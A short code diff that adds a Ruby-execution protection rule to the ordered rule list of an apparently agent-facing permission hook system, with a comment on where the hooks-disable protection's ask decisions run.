+    rule_ruby_exec_protect,
     # hooks-disable-protect's ASK decisions (unreadable --settings file, git
     # plumbing, `mode: ask`); its DENYs run from the early slot above.
     rule_hooks_disable_protect_ask,
